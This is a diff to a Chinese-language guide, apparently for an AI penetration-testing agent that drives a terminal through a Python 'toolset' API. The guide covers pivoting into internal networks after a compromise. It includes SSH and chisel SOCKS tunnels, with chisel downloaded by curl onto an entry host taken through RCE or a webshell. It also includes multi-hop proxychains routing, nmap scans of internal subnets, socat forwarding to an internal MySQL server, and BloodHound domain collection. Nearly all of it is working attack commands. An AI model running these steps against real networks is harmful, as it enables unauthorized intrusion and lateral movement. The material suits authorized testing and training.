@@ -42,21 +42,27 @@
 入口机 shell → 内网探测 → 建立 SOCKS 代理 → proxychains 扫描第二层 → 下一跳
 ```
 
+### 两种模式说明
+- **普通模式**：`t.send_keys()` — 直连目标，适用于公网/同层网络
+- **路由模式**：`t.send_keys_routed()` — 自动加 proxychains 前缀，适用于跨层内网
+
+流程：先建隧道 → `t.configure_route()` 配置代理链 → `t.send_keys_routed()` 执行命令
+
 ### 方式 A：SSH 动态端口转发（最优先）
 ```python
 import toolset, time
 t = toolset.terminal
 
 sid = t.new_session()
-# 1. SSH 动态端口转发（在入口机上建 SOCKS5 代理）
+# 1. SSH 动态端口转发
 t.send_keys(sid, "ssh -D 1080 -N -f user@<入口机IP>", enter=True)
 time.sleep(3)
 
-# 2. 配置 proxychains
-t.send_keys(sid, "echo 'socks5 127.0.0.1 1080' >> /etc/proxychains4.conf", enter=True)
+# 2. 一键配置路由
+t.configure_route(proxies=[{"type": "socks5", "host": "127.0.0.1", "port": 1080}])
 
-# 3. 通过代理扫描第二层内网
-t.send_keys(sid, "proxychains4 nmap -sT -Pn -p 22,80,445,3389 10.0.1.0/24", enter=True)
+# 3. 路由模式扫描第二层内网
+t.send_keys_routed(sid, "nmap -sT -Pn -p 22,80,445,3389 10.0.1.0/24", enter=True)
 time.sleep(30)
 print(t.get_output(sid))
 ```
@@ -73,7 +79,6 @@ time.sleep(2)
 
 # Session 2: 在入口机上运行 chisel client（需已获得 RCE）
 sid_target = t.new_session()
-# 假设已通过 webshell/RCE 在入口机执行：
 t.send_keys(sid_target, """
 curl -fSL https://github.com/jpillora/chisel/releases/download/v1.10.1/chisel_1.10.1_linux_amd64.gz -o /tmp/chisel.gz
 gunzip /tmp/chisel.gz && chmod +x /tmp/chisel
@@ -81,9 +86,10 @@ gunzip /tmp/chisel.gz && chmod +x /tmp/chisel
 """, enter=True)
 time.sleep(5)
 
-# Session 3: 沙箱端通过 SOCKS 代理扫描内网
+# 3. 配置路由 + 扫描
+t.configure_route(proxies=[{"type": "socks5", "host": "127.0.0.1", "port": 1080}])
 sid_scan = t.new_session()
-t.send_keys(sid_scan, "proxychains4 nmap -sT -Pn 10.0.1.0/24 -p 22,80,445,3389", enter=True)
+t.send_keys_routed(sid_scan, "nmap -sT -Pn 10.0.1.0/24 -p 22,80,445,3389", enter=True)
 time.sleep(30)
 print(t.get_output(sid_scan))
 ```
@@ -93,16 +99,20 @@ print(t.get_output(sid_scan))
 沙箱 ←chisel/ssh→ 入口机 ←chisel/ssh→ 内网机1 ←chisel/ssh→ 内网机2
      SOCKS:1080        SOCKS:1081            SOCKS:1082
 ```
-配置 proxychains 链：
-```
-# /etc/proxychains4.conf
-strict_chain
-[ProxyList]
-socks5 127.0.0.1 1080
-socks5 127.0.0.1 1081
+```python
+# 多跳路由配置（一次调用搞定，列表顺序 = 链路顺序）
+t.configure_route(
+    proxies=[
+        {"type": "socks5", "host": "127.0.0.1", "port": 1080},
+        {"type": "socks5", "host": "127.0.0.1", "port": 1081},
+    ],
+    chain_mode="strict_chain"
+)
+# 然后直接用 send_keys_routed 访问第三层
+t.send_keys_routed(sid, "nmap -sT -Pn 10.0.2.0/24", enter=True)
 ```
 
-### socat 端口转发（特定服务访问）
+### socat 端口转发（特定服务访问，无需路由模式）
 ```python
 # 把内网 MySQL 映射到本地
 t.send_keys(sid, "socat TCP-LISTEN:33306,fork TCP:<内网IP>:3306 &", enter=True)
@@ -119,6 +129,10 @@ t.send_keys(sid, "mysql -h 127.0.0.1 -P 33306 -u root -p", enter=True)
 import toolset, time
 t = toolset.terminal
 sid = t.new_session()
+
+# 如果目标在内网（需要通过隧道访问），先配置路由
+# t.configure_route(proxies=[{"type": "socks5", "host": "127.0.0.1", "port": 1080}])
+# 然后用 t.send_keys_routed() 替换下方的 t.send_keys()
 
 # 1a. BloodHound 数据采集
 t.send_keys(sid, "bloodhound-python -d corp.local -u 'user' -p 'pass' -ns <DC_IP> -c All", enter=True)
@@ -210,8 +224,13 @@ t = toolset.terminal
 # 创建终端会话
 sid = t.new_session()
 
-# 执行命令（enter=True 自动回车）
+# 普通模式 — 直连执行命令
 output = t.send_keys(sid, "nmap -sV -sC 10.0.0.1", enter=True)
+print(output)
+
+# 路由模式 — 先配置代理链，再用 send_keys_routed
+t.configure_route(proxies=[{"type": "socks5", "host": "127.0.0.1", "port": 1080}])
+output = t.send_keys_routed(sid, "nmap -sT -Pn 10.0.2.0/24", enter=True)
 print(output)
 
 # 等待命令完成后重新读取输出
